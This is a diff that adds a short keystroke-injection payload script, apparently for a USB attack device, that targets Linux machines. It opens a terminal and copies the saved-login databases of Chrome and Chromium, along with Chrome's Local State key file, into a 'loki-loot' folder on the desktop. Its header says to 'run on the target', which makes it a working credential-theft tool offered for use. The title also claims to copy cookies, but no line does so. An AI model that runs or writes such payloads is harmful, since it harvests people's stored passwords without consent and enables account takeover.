@@ -1,0 +1,13 @@
+REM TITLE: Copies Chrome and Chromium Login Data, Cookies and Local State to ~/Desktop/loki-loot
+REM OS: Linux
+REM RISK: medium - copies local data
+REM REQUIRES: Linux terminal
+REM USAGE: arm + run on the target
+DELAY 500
+CTRL ALT t
+DELAY 1000
+STRINGLN mkdir -p ~/Desktop/loki-loot
+STRINGLN cp ~/.config/google-chrome/Default/Login\ Data ~/Desktop/loki-loot/chrome-logins.db 2>/dev/null
+STRINGLN cp ~/.config/google-chrome/Local\ State ~/Desktop/loki-loot/chrome-local-state.json 2>/dev/null
+STRINGLN cp ~/.config/chromium/Default/Login\ Data ~/Desktop/loki-loot/chromium-logins.db 2>/dev/null
+STRINGLN ls -la ~/Desktop/loki-loot
